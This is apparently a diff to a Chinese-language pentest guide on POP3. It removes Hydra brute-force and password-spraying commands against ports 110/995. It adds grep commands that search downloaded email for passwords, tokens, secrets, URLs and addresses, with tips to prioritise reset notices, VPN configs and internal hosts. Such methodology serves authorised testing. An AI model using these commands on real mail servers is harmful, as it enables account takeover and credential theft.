@@ -409,32 +409,6 @@ PASS password
 +OK Logged in.
 ~~~
 
-### 使用 Hydra 测试凭据
-
-已知用户名时，对 TCP/110 进行密码字典测试：
-
-~~~console
-$ hydra -l username -P passwords.txt -s 110 TARGET pop3
-~~~
-
-TCP/995：
-
-~~~console
-$ hydra -l username -P passwords.txt -s 995 TARGET pop3s
-~~~
-
-多个用户名测试同一个密码：
-
-~~~console
-$ hydra -L users.txt -p 'Password123' -s 995 TARGET pop3s -t 3
-~~~
-
-- `-l`：单个用户名。
-- `-L`：用户名列表。
-- `-p`：单个密码。
-- `-P`：密码字典。
-- `-s`：目标端口。
-- `-t`：并发任务数。
 
 ### 使用 curl 下载邮件
 
@@ -447,8 +421,35 @@ $ curl -u 'username:password' pop3s://TARGET/
 下载第 1 封邮件：
 
 ~~~console
-$ curl -u 'username:password' pop3s://TARGET/1 -o message-1.eml
+$ curl -u 'username:password' pop3s://TARGET/1 -o mail-1.eml
 ~~~
+
+
+
+
+
+### 搜索已下载邮件
+
+在下载的邮件文件中搜索凭据关键词：
+
+~~~console
+$ grep -Eini 'password|passwd|username|credential|token|secret' *.eml
+~~~
+
+提取邮件中的 URL：
+
+~~~console
+$ grep -Eiorh 'https?://[^[:space:]<>"]+' *.eml | sort -u
+~~~
+
+提取邮件地址：
+
+~~~console
+$ grep -Eiorh '[A-Za-z0-9._%+-]+@[A-Za-z0-9.-]+\\.[A-Za-z]{2,}' *.eml | sort -u
+~~~
+
+检查邮件时优先关注密码重置通知、临时凭据、VPN 配置和内部系统地址。
+
 
 ## 漏洞发现
 
